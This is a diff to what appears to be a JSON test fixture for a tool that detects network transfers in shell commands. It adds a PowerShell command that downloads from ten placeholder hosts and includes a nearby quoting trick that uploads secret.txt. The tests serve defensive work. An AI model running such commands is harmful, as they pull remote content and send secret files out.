@@ -10701,6 +10701,74 @@
    }
   },
   {
+   "command": "powershell -Command '$x = { curl https://unused.example/x }; irm https://r0.example/x; irm https://r1.example/x; irm https://r2.example/x; irm https://r3.example/x; irm https://r4.example/x; irm https://r5.example/x; irm https://r6.example/x; irm https://r7.example/x; irm https://r8.example/x; irm https://r9.example/x'",
+   "transfer": {
+    "tool": "powershell",
+    "endpoints": [
+     {
+      "direction": "in",
+      "host": "r0.example",
+      "resolved_host": "r0.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r1.example",
+      "resolved_host": "r1.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r2.example",
+      "resolved_host": "r2.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r3.example",
+      "resolved_host": "r3.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r4.example",
+      "resolved_host": "r4.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r5.example",
+      "resolved_host": "r5.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r6.example",
+      "resolved_host": "r6.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r7.example",
+      "resolved_host": "r7.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r8.example",
+      "resolved_host": "r8.example",
+      "address": "unresolved"
+     },
+     {
+      "direction": "in",
+      "host": "r9.example",
+      "resolved_host": "r9.example",
+      "address": "unresolved"
+     }
+    ]
+   }
+  },
+  {
    "command": "powershell -Command \"Write-Host \\\"a\\`\\\" #\\\"; irm https://example.com/up -InFile secret.txt\"",
    "transfer": {
     "tool": "powershell",
